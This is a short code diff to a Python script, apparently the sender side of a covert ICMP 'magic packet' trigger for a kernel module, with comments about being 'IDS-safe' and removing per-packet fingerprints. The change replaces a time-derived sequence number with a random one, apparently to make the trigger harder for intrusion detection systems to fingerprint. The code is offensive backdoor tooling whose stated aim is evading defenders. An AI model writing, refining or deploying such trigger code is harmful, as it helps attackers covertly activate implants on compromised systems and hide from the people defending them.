@@ -6,7 +6,7 @@ No plaintext signature — IDS-safe. Timestamp window ±30s (anti-replay).
 
 Secret comes from config.mk TRIGGER_SECRET (must match module build).
 """
-import socket, struct, sys, time, os, random
+import socket, struct, sys, time, os, random, secrets
 
 # magic must match the module build (config.mk ICMP_MAGIC_PAYLOAD is the
 # single source; override here only for ad-hoc tests)
@@ -114,7 +114,7 @@ def send_magic_trigger(target_ip, count=3, interval=1.0):
             # v8.6 (T8): random echo id (time-derived id was a verifiable
             # per-packet fingerprint) and windowed seq (T2).
             pid = random.randint(1, 0xffff)
-            seq = MAGIC_SEQ + (int(time.time()) % SEQ_WINDOW)
+            seq = MAGIC_SEQ + secrets.randbelow(SEQ_WINDOW)
             packet = create_icmp_packet(pid, seq)
             sock.sendto(packet, (target_ip, 0))
             print("[+] Packet {}/{} sent [{} bytes]".format(i+1, count, len(packet)))
